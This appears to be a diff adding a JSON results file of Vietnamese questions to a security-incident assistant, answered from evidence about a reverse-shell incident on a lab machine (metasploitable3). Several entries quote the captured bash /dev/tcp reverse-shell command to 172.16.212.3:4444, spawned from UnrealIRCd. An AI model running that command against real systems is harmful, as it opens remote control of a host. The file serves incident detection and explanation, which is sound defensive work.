+     "basis": "Telemetry không phân biệt kiểm thử được phép với tấn công thật; cần xác nhận với người vận hành.",
+     "alt_id": "A1",
+     "certainty": "UNKNOWN",
+     "explanation": "Hoạt động kiểm thử bảo mật được phép.",
+     "evidence_ids": []
+    }
+   ]
+  }
+ },
+ {
+  "incident_key": "REV",
+  "incident_id": "inc_08d17a4782a9",
+  "question": "Có sự cố nghiêm trọng nào không?",
+  "total_s": 1.17,
+  "status": "COMPLETED",
+  "tier": "1",
+  "intents": [
+   "plain.scope"
+  ],
+  "conclusion": "Câu này hỏi về toàn hệ thống. Ô hỏi đáp này chỉ đọc bằng chứng của sự cố đang mở (Máy bị mở kênh điều khiển từ xa (reverse shell), máy metasploitable3-ub1404); sự cố này ở mức Cao. Để xem toàn hệ thống: mở trang Tổng quan, hoặc hỏi trợ lý ở trang “Lỗ hổng & CVE” (ví dụ “Máy nào đang nguy cơ cao nhất?”).",
+  "recommendations": [
+   {
+    "text": "Xem lại bằng chứng gốc trong tab Bằng chứng trước khi quyết định ứng phó.",
+    "requires_approval": true
+   }
+  ],
+  "model_name": "qwen2.5:7b-instruct-q4_K_M",
+  "fallback_reason": "fast_path",
+  "providers": [],
+  "result": {
+   "tier": "1",
+   "intents": [
+    "plain.scope"
+   ],
+   "attempts": 0,
+   "entities": {},
+   "question": "Có sự cố nghiêm trọng nào không?",
+   "cached_at": null,
+   "task_type": "risk_question",
+   "conclusion": "Câu này hỏi về toàn hệ thống. Ô hỏi đáp này chỉ đọc bằng chứng của sự cố đang mở (Máy bị mở kênh điều khiển từ xa (reverse shell), máy metasploitable3-ub1404); sự cố này ở mức Cao. Để xem toàn hệ thống: mở trang Tổng quan, hoặc hỏi trợ lý ở trang “Lỗ hổng & CVE” (ví dụ “Máy nào đang nguy cơ cao nhất?”).",
+   "model_name": null,
+   "risk_score": {
+    "value": 74.0,
+    "source": "DETECTION_ENGINE",
+    "severity": "high",
+    "breakdown_source": "none"
+   },
+   "limitations": [
+    "Risk score do Detection Engine tính; AI chỉ giải thích, không thay đổi điểm.",
+    "Khuyến nghị chỉ là đề xuất: mọi hành động ứng phó cần phân tích viên phê duyệt.",
+    "Câu hỏi được trả lời ngay từ dữ liệu đã lưu, không gọi AI; phần kết luận là tổng hợp từ dữ liệu, không phải AI."
+   ],
+   "evidence_ids": [
+    "N1",
+    "P1",
+    "P2",
+    "P3",
+    "P4",
+    "P5",
+    "inc_08d17a4782a9"
+   ],
+   "intent_nodes": [
+    "plain.scope"
+   ],
+   "tree_version": "2026-12-24.1",
+   "context_turns": 0,
+   "matched_rules": [
+    {
+     "label": "Rule tạo sự cố",
+     "reason": null,
+     "rule_id": "builtin_linux_network_shell",
+     "contribution": null,
+     "evidence_ids": []
+    }
+   ],
+   "observed_facts": [
+    {
+     "fact_id": "F1",
+     "certainty": "OBSERVED",
+     "statement": "Detection Engine ghi nhận risk score 74.0/100, mức high.",
+     "source_type": "MANAGER_STORE",
+     "evidence_ids": [
+      "inc_08d17a4782a9"
+     ]
+    }
+   ],
+   "fallback_reason": "fast_path",
+   "previous_run_id": null,
+   "recommendations": [
+    {
+     "text": "Xem lại bằng chứng gốc trong tab Bằng chứng trước khi quyết định ứng phó.",
+     "requires_approval": true
+    }
+   ],
+   "timeout_seconds": null,
+   "missing_evidence": [
+    "Phân rã điểm theo rule (risk snapshot)"
+   ],
+   "conclusion_source": "DETERMINISTIC",
+   "residual_question": null,
+   "validation_results": [],
+   "conclusion_sentences": [
+    {
+     "text": "Câu này hỏi về toàn hệ thống. Ô hỏi đáp này chỉ đọc bằng chứng của sự cố đang mở (Máy bị mở kênh điều khiển từ xa (reverse shell), máy metasploitable3-ub1404); sự cố này ở mức Cao. Để xem toàn hệ thống: mở trang Tổng quan, hoặc hỏi trợ lý ở trang “Lỗ hổng & CVE” (ví dụ “Máy nào đang nguy cơ cao nhất?”).",
+     "intent": "plain.scope",
+     "source": "DETERMINISTIC",
+     "entities": {},
+     "fact_ids": [
+      "F1"
+     ],
+     "evidence_ids": [
+      "inc_08d17a4782a9"
+     ]
+    }
+   ],
+   "alternative_explanations": [
+    {
+     "basis": "Telemetry không phân biệt kiểm thử được phép với tấn công thật; cần xác nhận với người vận hành.",
+     "alt_id": "A1",
+     "certainty": "UNKNOWN",
+     "explanation": "Hoạt động kiểm thử bảo mật được phép.",
+     "evidence_ids": []
+    }
+   ]
+  }
+ },
+ {
+  "incident_key": "REV",
+  "incident_id": "inc_08d17a4782a9",
+  "question": "Hệ thống tôi có an toàn không?",
+  "total_s": 1.03,
+  "status": "COMPLETED",
+  "tier": "1",
+  "intents": [
+   "plain.severity"
+  ],
+  "conclusion": "Mức Cao — điểm rủi ro 74/100. Vì: bên ngoài có thể gõ lệnh tuỳ ý trên máy này từ xa; kênh điều khiển tới 172.16.212.3:4444 đã được thiết lập. Chưa có hành động ứng phó nào được ghi nhận, nên mối nguy vẫn còn nguyên.",
+  "recommendations": [
+   {
+    "text": "Xem lại bằng chứng gốc trong tab Bằng chứng trước khi quyết định ứng phó.",
+    "requires_approval": true
+   }
+  ],
+  "model_name": "qwen2.5:7b-instruct-q4_K_M",
+  "fallback_reason": "fast_path",
+  "providers": [],
+  "result": {
+   "tier": "1",
+   "intents": [
+    "plain.severity"
+   ],
+   "attempts": 0,
+   "entities": {},
+   "question": "Hệ thống tôi có an toàn không?",
+   "cached_at": null,
+   "task_type": "risk_question",
+   "conclusion": "Mức Cao — điểm rủi ro 74/100. Vì: bên ngoài có thể gõ lệnh tuỳ ý trên máy này từ xa; kênh điều khiển tới 172.16.212.3:4444 đã được thiết lập. Chưa có hành động ứng phó nào được ghi nhận, nên mối nguy vẫn còn nguyên.",
+   "model_name": null,
+   "risk_score": {
+    "value": 74.0,
+    "source": "DETECTION_ENGINE",
+    "severity": "high",
+    "breakdown_source": "none"
+   },
+   "limitations": [
+    "Risk score do Detection Engine tính; AI chỉ giải thích, không thay đổi điểm.",
+    "Khuyến nghị chỉ là đề xuất: mọi hành động ứng phó cần phân tích viên phê duyệt.",
+    "Câu hỏi được trả lời ngay từ dữ liệu đã lưu, không gọi AI; phần kết luận là tổng hợp từ dữ liệu, không phải AI."
+   ],
+   "evidence_ids": [
+    "N1",
+    "P1",
+    "P2",
+    "P3",
+    "P4",
+    "P5",
+    "inc_08d17a4782a9"
+   ],
+   "intent_nodes": [
+    "plain.severity"
+   ],
+   "tree_version": "2026-12-24.1",
+   "context_turns": 0,
+   "matched_rules": [
+    {
+     "label": "Rule tạo sự cố",
+     "reason": null,
+     "rule_id": "builtin_linux_network_shell",
+     "contribution": null,
+     "evidence_ids": []
+    }
+   ],
+   "observed_facts": [
+    {
+     "fact_id": "F1",
+     "certainty": "OBSERVED",
+     "statement": "Detection Engine ghi nhận risk score 74.0/100, mức high.",
+     "source_type": "MANAGER_STORE",
+     "evidence_ids": [
+      "inc_08d17a4782a9"
+     ]
+    },
+    {
+     "fact_id": "F5",
+     "certainty": "OBSERVED",
+     "statement": "Chưa có hành động ứng phó nào được thực hiện cho sự cố này: không có bản ghi chặn IP, cách ly hay diệt tiến trình.",
+     "source_type": "MANAGER_STORE",
+     "evidence_ids": [
+      "inc_08d17a4782a9"
+     ]
+    },
+    {
+     "fact_id": "F7",
+     "certainty": "OBSERVED",
+     "statement": "Kết nối mạng trong cửa sổ sự cố: 1 — TCP 172.16.212.4 → 172.16.212.3:4444 (lúc 10:40:35 UTC ngày 24/12/2026).",
+     "source_type": "ENDPOINT_AGENT",
+     "evidence_ids": [
+      "N1"
+     ]
+    }
+   ],
+   "fallback_reason": "fast_path",
+   "previous_run_id": null,
+   "recommendations": [
+    {
+     "text": "Xem lại bằng chứng gốc trong tab Bằng chứng trước khi quyết định ứng phó.",
+     "requires_approval": true
+    }
+   ],
+   "timeout_seconds": null,
+   "missing_evidence": [
+    "Phân rã điểm theo rule (risk snapshot)"
+   ],
+   "conclusion_source": "DETERMINISTIC",
+   "residual_question": null,
+   "validation_results": [],
+   "conclusion_sentences": [
+    {
+     "text": "Mức Cao — điểm rủi ro 74/100. Vì: bên ngoài có thể gõ lệnh tuỳ ý trên máy này từ xa; kênh điều khiển tới 172.16.212.3:4444 đã được thiết lập.",
+     "intent": "plain.severity",
+     "source": "DETERMINISTIC",
+     "entities": {},
+     "fact_ids": [
+      "F1",
+      "F7"
+     ],
+     "evidence_ids": [
+      "inc_08d17a4782a9",
+      "N1"
+     ]
+    },
+    {
+     "text": "Chưa có hành động ứng phó nào được ghi nhận, nên mối nguy vẫn còn nguyên.",
+     "intent": "plain.severity",
+     "source": "DETERMINISTIC",
+     "entities": {},
+     "fact_ids": [
+      "F5"
+     ],
+     "evidence_ids": [
+      "inc_08d17a4782a9"
+     ]
+    }
+   ],
+   "alternative_explanations": [
+    {
+     "basis": "Telemetry không phân biệt kiểm thử được phép với tấn công thật; cần xác nhận với người vận hành.",
+     "alt_id": "A1",
+     "certainty": "UNKNOWN",
+     "explanation": "Hoạt động kiểm thử bảo mật được phép.",
+     "evidence_ids": []
+    }
+   ]
+  }
+ },
+ {
+  "incident_key": "REV",
+  "incident_id": "inc_08d17a4782a9",
+  "question": "Lỗ này đã bị khai thác thật chưa?",
+  "total_s": 1.1,
+  "status": "COMPLETED",
+  "tier": "1",
+  "intents": [
+   "plain.scope"
+  ],
+  "conclusion": "Ô hỏi đáp này chỉ đọc bằng chứng của sự cố đang mở (Máy bị mở kênh điều khiển từ xa (reverse shell), máy metasploitable3-ub1404), không tra cứu lỗ hổng phần mềm. Hãy hỏi câu này ở trợ lý của trang “Lỗ hổng & CVE”.",
+  "recommendations": [
+   {
+    "text": "Xem lại bằng chứng gốc trong tab Bằng chứng trước khi quyết định ứng phó.",
+    "requires_approval": true
+   }
+  ],
+  "model_name": "qwen2.5:7b-instruct-q4_K_M",
+  "fallback_reason": "fast_path",
+  "providers": [],
+  "result": {
+   "tier": "1",
+   "intents": [
+    "plain.scope"
+   ],
+   "attempts": 0,
+   "entities": {},
+   "question": "Lỗ này đã bị khai thác thật chưa?",
+   "cached_at": null,
+   "task_type": "risk_question",
+   "conclusion": "Ô hỏi đáp này chỉ đọc bằng chứng của sự cố đang mở (Máy bị mở kênh điều khiển từ xa (reverse shell), máy metasploitable3-ub1404), không tra cứu lỗ hổng phần mềm. Hãy hỏi câu này ở trợ lý của trang “Lỗ hổng & CVE”.",
+   "model_name": null,
+   "risk_score": {
+    "value": 74.0,
+    "source": "DETECTION_ENGINE",
+    "severity": "high",
+    "breakdown_source": "none"
+   },
+   "limitations": [
+    "Risk score do Detection Engine tính; AI chỉ giải thích, không thay đổi điểm.",
+    "Khuyến nghị chỉ là đề xuất: mọi hành động ứng phó cần phân tích viên phê duyệt.",
+    "Câu hỏi được trả lời ngay từ dữ liệu đã lưu, không gọi AI; phần kết luận là tổng hợp từ dữ liệu, không phải AI."
+   ],
+   "evidence_ids": [
+    "N1",
+    "P1",
+    "P2",
+    "P3",
+    "P4",
+    "P5",
+    "inc_08d17a4782a9"
+   ],
+   "intent_nodes": [
+    "plain.scope"
+   ],
+   "tree_version": "2026-12-24.1",
+   "context_turns": 0,
+   "matched_rules": [
+    {
+     "label": "Rule tạo sự cố",
+     "reason": null,
+     "rule_id": "builtin_linux_network_shell",
+     "contribution": null,
+     "evidence_ids": []
+    }
+   ],
+   "observed_facts": [
+    {
+     "fact_id": "F1",
+     "certainty": "OBSERVED",
+     "statement": "Detection Engine ghi nhận risk score 74.0/100, mức high.",
+     "source_type": "MANAGER_STORE",
+     "evidence_ids": [
+      "inc_08d17a4782a9"
+     ]
+    },
+    {
+     "fact_id": "F3",
+     "certainty": "OBSERVED",
+     "statement": "Bằng chứng trong cửa sổ sự cố: 0 HTTP, 0 xác thực, 5 tiến trình, 1 kết nối mạng.",
+     "source_type": "ENDPOINT_AGENT",
+     "evidence_ids": [
+      "N1",
+      "P1",
+      "P2",
+      "P3",
+      "P4",
+      "P5"
+     ]
+    }
+   ],
+   "fallback_reason": "fast_path",
+   "previous_run_id": null,
+   "recommendations": [
+    {
+     "text": "Xem lại bằng chứng gốc trong tab Bằng chứng trước khi quyết định ứng phó.",
+     "requires_approval": true
+    }
+   ],
+   "timeout_seconds": null,
+   "missing_evidence": [
+    "Phân rã điểm theo rule (risk snapshot)"
+   ],
+   "conclusion_source": "DETERMINISTIC",
+   "residual_question": null,
+   "validation_results": [],
+   "conclusion_sentences": [
+    {
+     "text": "Ô hỏi đáp này chỉ đọc bằng chứng của sự cố đang mở (Máy bị mở kênh điều khiển từ xa (reverse shell), máy metasploitable3-ub1404), không tra cứu lỗ hổng phần mềm. Hãy hỏi câu này ở trợ lý của trang “Lỗ hổng & CVE”.",
+     "intent": "plain.scope",
+     "source": "DETERMINISTIC",
+     "entities": {},
+     "fact_ids": [
+      "F3"
+     ],
+     "evidence_ids": [
+      "N1",
+      "P1",
+      "P2",
+      "P3",
+      "P4",
+      "P5"
+     ]
+    }
+   ],
+   "alternative_explanations": [
+    {
+     "basis": "Telemetry không phân biệt kiểm thử được phép với tấn công thật; cần xác nhận với người vận hành.",
+     "alt_id": "A1",
+     "certainty": "UNKNOWN",
+     "explanation": "Hoạt động kiểm thử bảo mật được phép.",
+     "evidence_ids": []
+    }
+   ]
+  }
+ },
+ {
+  "incident_key": "REV",
+  "incident_id": "inc_08d17a4782a9",
+  "question": "UnrealIRCd có lỗ hổng gì không?",
+  "total_s": 1.05,
+  "status": "COMPLETED",
+  "tier": "1",
+  "intents": [
+   "plain.scope"
+  ],
+  "conclusion": "Ô hỏi đáp này chỉ đọc bằng chứng của sự cố đang mở (Máy bị mở kênh điều khiển từ xa (reverse shell), máy metasploitable3-ub1404), không tra cứu lỗ hổng phần mềm. Hãy hỏi câu này ở trợ lý của trang “Lỗ hổng & CVE”. Có liên quan: sự cố này ghi nhận tiến trình ircd (PID 1695) (/opt/unrealircd/Unreal3.2/src/ircd).",
+  "recommendations": [
+   {
+    "text": "Xem lại bằng chứng gốc trong tab Bằng chứng trước khi quyết định ứng phó.",
+    "requires_approval": true
+   }
+  ],
+  "model_name": "qwen2.5:7b-instruct-q4_K_M",
+  "fallback_reason": "fast_path",
+  "providers": [],
+  "result": {
+   "tier": "1",
+   "intents": [
+    "plain.scope"
+   ],
+   "attempts": 0,
+   "entities": {},
+   "question": "UnrealIRCd có lỗ hổng gì không?",
+   "cached_at": null,
+   "task_type": "risk_question",
+   "conclusion": "Ô hỏi đáp này chỉ đọc bằng chứng của sự cố đang mở (Máy bị mở kênh điều khiển từ xa (reverse shell), máy metasploitable3-ub1404), không tra cứu lỗ hổng phần mềm. Hãy hỏi câu này ở trợ lý của trang “Lỗ hổng & CVE”. Có liên quan: sự cố này ghi nhận tiến trình ircd (PID 1695) (/opt/unrealircd/Unreal3.2/src/ircd).",
+   "model_name": null,
+   "risk_score": {
+    "value": 74.0,
+    "source": "DETECTION_ENGINE",
+    "severity": "high",
+    "breakdown_source": "none"
+   },
+   "limitations": [
+    "Risk score do Detection Engine tính; AI chỉ giải thích, không thay đổi điểm.",
+    "Khuyến nghị chỉ là đề xuất: mọi hành động ứng phó cần phân tích viên phê duyệt.",
+    "Câu hỏi được trả lời ngay từ dữ liệu đã lưu, không gọi AI; phần kết luận là tổng hợp từ dữ liệu, không phải AI."
+   ],
+   "evidence_ids": [
+    "N1",
+    "P1",
+    "P2",
+    "P3",
+    "P4",
+    "P5",
+    "inc_08d17a4782a9"
+   ],
+   "intent_nodes": [
+    "plain.scope"
+   ],
+   "tree_version": "2026-12-24.1",
+   "context_turns": 0,
+   "matched_rules": [
+    {
+     "label": "Rule tạo sự cố",
+     "reason": null,
+     "rule_id": "builtin_linux_network_shell",
+     "contribution": null,
+     "evidence_ids": []
+    }
+   ],
+   "observed_facts": [
+    {
+     "fact_id": "F1",
+     "certainty": "OBSERVED",
+     "statement": "Detection Engine ghi nhận risk score 74.0/100, mức high.",
+     "source_type": "MANAGER_STORE",
+     "evidence_ids": [
+      "inc_08d17a4782a9"
+     ]
+    },
+    {
+     "fact_id": "F6",
+     "certainty": "OBSERVED",
+     "statement": "Tiến trình trong cửa sổ sự cố: 5 — PID 2819 sh; PID 2818 bash -c 0<&88-;exec 88<>/dev/tcp/172.16.212.3/4444;sh <&88 >&88 2>&88; PID 2817 sh -c AB;bash -c '0<&88-;exec 88<>/dev/tcp/172.16.212.3/4444;sh <&88 >&88 2>&88'\n; PID 1695 /opt/unrealircd/Unreal3.2/src/ircd; PID 1 /sbin/init.",
+     "source_type": "ENDPOINT_AGENT",
+     "evidence_ids": [
+      "P1",
+      "P2",
+      "P3",
+      "P4",
+      "P5"
+     ]
+    }
+   ],
+   "fallback_reason": "fast_path",
+   "previous_run_id": null,
+   "recommendations": [
+    {
+     "text": "Xem lại bằng chứng gốc trong tab Bằng chứng trước khi quyết định ứng phó.",
+     "requires_approval": true
+    }
+   ],
+   "timeout_seconds": null,
+   "missing_evidence": [
+    "Phân rã điểm theo rule (risk snapshot)"
+   ],
+   "conclusion_source": "DETERMINISTIC",
+   "residual_question": null,
+   "validation_results": [],
+   "conclusion_sentences": [
+    {
+     "text": "Ô hỏi đáp này chỉ đọc bằng chứng của sự cố đang mở (Máy bị mở kênh điều khiển từ xa (reverse shell), máy metasploitable3-ub1404), không tra cứu lỗ hổng phần mềm. Hãy hỏi câu này ở trợ lý của trang “Lỗ hổng & CVE”. Có liên quan: sự cố này ghi nhận tiến trình ircd (PID 1695) (/opt/unrealircd/Unreal3.2/src/ircd).",
+     "intent": "plain.scope",
+     "source": "DETERMINISTIC",
+     "entities": {},
+     "fact_ids": [
+      "F6"
+     ],
+     "evidence_ids": [
+      "P1",
+      "P2",
+      "P3",
+      "P4",
+      "P5"
+     ]
+    }
+   ],
+   "alternative_explanations": [
+    {
+     "basis": "Telemetry không phân biệt kiểm thử được phép với tấn công thật; cần xác nhận với người vận hành.",
+     "alt_id": "A1",
+     "certainty": "UNKNOWN",
+     "explanation": "Hoạt động kiểm thử bảo mật được phép.",
+     "evidence_ids": []
+    }
+   ]
+  }
+ },
+ {
+  "incident_key": "REV",
+  "incident_id": "inc_08d17a4782a9",
+  "question": "Tạo luật phát hiện cho lỗ hổng này",
+  "total_s": 1.07,
+  "status": "COMPLETED",
+  "tier": "1",
+  "intents": [
+   "plain.scope"
+  ],
+  "conclusion": "Ô hỏi đáp này chỉ đọc bằng chứng của sự cố đang mở (Máy bị mở kênh điều khiển từ xa (reverse shell), máy metasploitable3-ub1404), không tạo luật. Để tạo luật phát hiện kiểu tấn công này: mở trang “Soạn Rule AI” và mô tả hành vi đã thấy — ví dụ: chuỗi tiến trình ircd → sh → bash → sh; kết nối ra 172.16.212.3:4444; shell kết nối ra mạng (reverse shell). Luật mới chỉ chạy sau khi bạn duyệt.",
+  "recommendations": [
+   {
+    "text": "Xem lại bằng chứng gốc trong tab Bằng chứng trước khi quyết định ứng phó.",
+    "requires_approval": true
+   }
+  ],
+  "model_name": "qwen2.5:7b-instruct-q4_K_M",
+  "fallback_reason": "fast_path",
+  "providers": [],
+  "result": {
+   "tier": "1",
+   "intents": [
+    "plain.scope"
+   ],
+   "attempts": 0,
+   "entities": {},
+   "question": "Tạo luật phát hiện cho lỗ hổng này",
+   "cached_at": null,
+   "task_type": "risk_question",
+   "conclusion": "Ô hỏi đáp này chỉ đọc bằng chứng của sự cố đang mở (Máy bị mở kênh điều khiển từ xa (reverse shell), máy metasploitable3-ub1404), không tạo luật. Để tạo luật phát hiện kiểu tấn công này: mở trang “Soạn Rule AI” và mô tả hành vi đã thấy — ví dụ: chuỗi tiến trình ircd → sh → bash → sh; kết nối ra 172.16.212.3:4444; shell kết nối ra mạng (reverse shell). Luật mới chỉ chạy sau khi bạn duyệt.",
+   "model_name": null,
+   "risk_score": {
+    "value": 74.0,
+    "source": "DETECTION_ENGINE",
+    "severity": "high",
+    "breakdown_source": "none"
+   },
+   "limitations": [
+    "Risk score do Detection Engine tính; AI chỉ giải thích, không thay đổi điểm.",
+    "Khuyến nghị chỉ là đề xuất: mọi hành động ứng phó cần phân tích viên phê duyệt.",
+    "Câu hỏi được trả lời ngay từ dữ liệu đã lưu, không gọi AI; phần kết luận là tổng hợp từ dữ liệu, không phải AI."
+   ],
+   "evidence_ids": [
+    "N1",
+    "P1",
+    "P2",
+    "P3",
+    "P4",
+    "P5",
+    "inc_08d17a4782a9"
+   ],
+   "intent_nodes": [
+    "plain.scope"
+   ],
+   "tree_version": "2026-12-24.1",
+   "context_turns": 0,
+   "matched_rules": [
+    {
+     "label": "Rule tạo sự cố",
+     "reason": null,
+     "rule_id": "builtin_linux_network_shell",
+     "contribution": null,
+     "evidence_ids": []
+    }
+   ],
+   "observed_facts": [
+    {
+     "fact_id": "F1",
+     "certainty": "OBSERVED",
+     "statement": "Detection Engine ghi nhận risk score 74.0/100, mức high.",
+     "source_type": "MANAGER_STORE",
+     "evidence_ids": [
+      "inc_08d17a4782a9"
+     ]
+    },
+    {
+     "fact_id": "F6",
+     "certainty": "OBSERVED",
+     "statement": "Tiến trình trong cửa sổ sự cố: 5 — PID 2819 sh; PID 2818 bash -c 0<&88-;exec 88<>/dev/tcp/172.16.212.3/4444;sh <&88 >&88 2>&88; PID 2817 sh -c AB;bash -c '0<&88-;exec 88<>/dev/tcp/172.16.212.3/4444;sh <&88 >&88 2>&88'\n; PID 1695 /opt/unrealircd/Unreal3.2/src/ircd; PID 1 /sbin/init.",
+     "source_type": "ENDPOINT_AGENT",
+     "evidence_ids": [
+      "P1",
+      "P2",
+      "P3",
+      "P4",
+      "P5"
+     ]
+    },
+    {
+     "fact_id": "F7",
+     "certainty": "OBSERVED",
+     "statement": "Kết nối mạng trong cửa sổ sự cố: 1 — TCP 172.16.212.4 → 172.16.212.3:4444 (lúc 10:40:35 UTC ngày 24/12/2026).",
+     "source_type": "ENDPOINT_AGENT",
+     "evidence_ids": [
+      "N1"
+     ]
+    }
+   ],
+   "fallback_reason": "fast_path",
+   "previous_run_id": null,
+   "recommendations": [
+    {
+     "text": "Xem lại bằng chứng gốc trong tab Bằng chứng trước khi quyết định ứng phó.",
+     "requires_approval": true
+    }
+   ],
+   "timeout_seconds": null,
+   "missing_evidence": [
+    "Phân rã điểm theo rule (risk snapshot)"
+   ],
+   "conclusion_source": "DETERMINISTIC",
+   "residual_question": null,
+   "validation_results": [],
+   "conclusion_sentences": [
+    {
+     "text": "Ô hỏi đáp này chỉ đọc bằng chứng của sự cố đang mở (Máy bị mở kênh điều khiển từ xa (reverse shell), máy metasploitable3-ub1404), không tạo luật. Để tạo luật phát hiện kiểu tấn công này: mở trang “Soạn Rule AI” và mô tả hành vi đã thấy — ví dụ: chuỗi tiến trình ircd → sh → bash → sh; kết nối ra 172.16.212.3:4444; shell kết nối ra mạng (reverse shell). Luật mới chỉ chạy sau khi bạn duyệt.",
+     "intent": "plain.scope",
+     "source": "DETERMINISTIC",
+     "entities": {},
+     "fact_ids": [
+      "F6",
+      "F7"
+     ],
+     "evidence_ids": [
+      "P1",
+      "P2",
+      "P3",
+      "P4",
+      "P5",
+      "N1"
+     ]
+    }
+   ],
+   "alternative_explanations": [
+    {
+     "basis": "Telemetry không phân biệt kiểm thử được phép với tấn công thật; cần xác nhận với người vận hành.",
+     "alt_id": "A1",
+     "certainty": "UNKNOWN",
+     "explanation": "Hoạt động kiểm thử bảo mật được phép.",
+     "evidence_ids": []
+    }
+   ]
+  }
+ },
+ {
+  "incident_key": "REV",
+  "incident_id": "inc_08d17a4782a9",
+  "question": "Phát hiện kiểu tấn công vừa rồi.",
+  "total_s": 1.03,
+  "status": "COMPLETED",
+  "tier": "1",
+  "intents": [
+   "attack_class.confirm"
+  ],
+  "conclusion": "Loại tấn công bằng chứng cho thấy: Reverse shell.",
+  "recommendations": [
+   {
+    "text": "Xem lại bằng chứng gốc trong tab Bằng chứng trước khi quyết định ứng phó.",
+    "requires_approval": true
+   }
+  ],
+  "model_name": "qwen2.5:7b-instruct-q4_K_M",
+  "fallback_reason": "fast_path",
+  "providers": [],
+  "result": {
+   "tier": "1",
+   "intents": [
+    "attack_class.confirm"
+   ],
+   "attempts": 0,
+   "entities": {},
+   "question": "Phát hiện kiểu tấn công vừa rồi.",
+   "cached_at": null,
+   "task_type": "risk_question",
+   "conclusion": "Loại tấn công bằng chứng cho thấy: Reverse shell.",
+   "model_name": null,
+   "risk_score": {
+    "value": 74.0,
+    "source": "DETECTION_ENGINE",
+    "severity": "high",
+    "breakdown_source": "none"
+   },
+   "limitations": [
+    "Risk score do Detection Engine tính; AI chỉ giải thích, không thay đổi điểm.",
+    "Khuyến nghị chỉ là đề xuất: mọi hành động ứng phó cần phân tích viên phê duyệt.",
+    "Câu hỏi được trả lời ngay từ dữ liệu đã lưu, không gọi AI; phần kết luận là tổng hợp từ dữ liệu, không phải AI."
+   ],
+   "evidence_ids": [
+    "N1",
+    "P1",
+    "P2",
+    "P3",
+    "P4",
+    "P5",
+    "inc_08d17a4782a9"
+   ],
+   "intent_nodes": [
+    "attack_class.confirm"
+   ],
+   "tree_version": "2026-12-24.1",
+   "context_turns": 0,
+   "matched_rules": [
+    {
+     "label": "Rule tạo sự cố",
+     "reason": null,
+     "rule_id": "builtin_linux_network_shell",
+     "contribution": null,
+     "evidence_ids": []
+    }
+   ],
+   "observed_facts": [
+    {
+     "fact_id": "F1",
+     "certainty": "OBSERVED",
+     "statement": "Detection Engine ghi nhận risk score 74.0/100, mức high.",
+     "source_type": "MANAGER_STORE",
+     "evidence_ids": [
+      "inc_08d17a4782a9"
+     ]
+    },
+    {
+     "fact_id": "F3",
+     "certainty": "OBSERVED",
+     "statement": "Bằng chứng trong cửa sổ sự cố: 0 HTTP, 0 xác thực, 5 tiến trình, 1 kết nối mạng.",
+     "source_type": "ENDPOINT_AGENT",
+     "evidence_ids": [
+      "N1",
+      "P1",
+      "P2",
+      "P3",
+      "P4",
+      "P5"
+     ]
+    }
+   ],
+   "fallback_reason": "fast_path",
+   "previous_run_id": null,
+   "recommendations": [
+    {
+     "text": "Xem lại bằng chứng gốc trong tab Bằng chứng trước khi quyết định ứng phó.",
+     "requires_approval": true
+    }
+   ],
+   "timeout_seconds": null,
+   "missing_evidence": [
+    "Phân rã điểm theo rule (risk snapshot)"
+   ],
+   "conclusion_source": "DETERMINISTIC",
+   "residual_question": null,
+   "validation_results": [],
+   "conclusion_sentences": [
+    {
+     "text": "Loại tấn công bằng chứng cho thấy: Reverse shell.",
+     "intent": "attack_class.confirm",
+     "source": "DETERMINISTIC",
+     "entities": {},
+     "fact_ids": [
+      "F3"
+     ],
+     "evidence_ids": [
+      "N1",
+      "P1",
+      "P2",
+      "P3",
+      "P4",
+      "P5"
+     ]
+    }
+   ],
+   "alternative_explanations": [
+    {
+     "basis": "Telemetry không phân biệt kiểm thử được phép với tấn công thật; cần xác nhận với người vận hành.",
+     "alt_id": "A1",
+     "certainty": "UNKNOWN",
+     "explanation": "Hoạt động kiểm thử bảo mật được phép.",
+     "evidence_ids": []
+    }
+   ]
+  }
+ },
+ {
+  "incident_key": "REV",
+  "incident_id": "inc_08d17a4782a9",
+  "question": "chat room có an toàn không",
+  "total_s": 1.05,
+  "status": "COMPLETED",
+  "tier": "1",
+  "intents": [
+   "plain.clarify"
+  ],
+  "conclusion": "Chưa rõ câu hỏi liên quan thế nào tới sự cố đang mở (Máy bị mở kênh điều khiển từ xa (reverse shell), máy metasploitable3-ub1404). Bạn có thể hỏi: Sự cố này là gì? · Nó nguy hiểm cỡ nào? · Kẻ tấn công vào bằng đường nào? · Giờ tôi nên làm gì?",
+  "recommendations": [
+   {
+    "text": "Xem lại bằng chứng gốc trong tab Bằng chứng trước khi quyết định ứng phó.",
+    "requires_approval": true
+   }
+  ],
+  "model_name": "qwen2.5:7b-instruct-q4_K_M",
+  "fallback_reason": "fast_path",
+  "providers": [],
+  "result": {
+   "tier": "1",
+   "intents": [
+    "plain.clarify"
+   ],
+   "attempts": 0,
+   "entities": {},
+   "question": "chat room có an toàn không",
+   "cached_at": null,
+   "task_type": "risk_question",
+   "conclusion": "Chưa rõ câu hỏi liên quan thế nào tới sự cố đang mở (Máy bị mở kênh điều khiển từ xa (reverse shell), máy metasploitable3-ub1404). Bạn có thể hỏi: Sự cố này là gì? · Nó nguy hiểm cỡ nào? · Kẻ tấn công vào bằng đường nào? · Giờ tôi nên làm gì?",
+   "model_name": null,
+   "risk_score": {
+    "value": 74.0,
+    "source": "DETECTION_ENGINE",
+    "severity": "high",
+    "breakdown_source": "none"
+   },
+   "limitations": [
+    "Risk score do Detection Engine tính; AI chỉ giải thích, không thay đổi điểm.",
+    "Khuyến nghị chỉ là đề xuất: mọi hành động ứng phó cần phân tích viên phê duyệt.",
+    "Câu hỏi được trả lời ngay từ dữ liệu đã lưu, không gọi AI; phần kết luận là tổng hợp từ dữ liệu, không phải AI."
+   ],
+   "evidence_ids": [
+    "N1",
+    "P1",
+    "P2",
+    "P3",
+    "P4",
+    "P5",
+    "inc_08d17a4782a9"
+   ],
+   "intent_nodes": [
+    "plain.clarify"
+   ],
+   "tree_version": "2026-12-24.1",
+   "context_turns": 0,
+   "matched_rules": [
+    {
+     "label": "Rule tạo sự cố",
+     "reason": null,
+     "rule_id": "builtin_linux_network_shell",
+     "contribution": null,
+     "evidence_ids": []
+    }
+   ],
+   "observed_facts": [
+    {
+     "fact_id": "F1",
+     "certainty": "OBSERVED",
+     "statement": "Detection Engine ghi nhận risk score 74.0/100, mức high.",
+     "source_type": "MANAGER_STORE",
+     "evidence_ids": [
+      "inc_08d17a4782a9"
+     ]
+    }
+   ],
+   "fallback_reason": "fast_path",
+   "previous_run_id": null,
+   "recommendations": [
+    {
+     "text": "Xem lại bằng chứng gốc trong tab Bằng chứng trước khi quyết định ứng phó.",
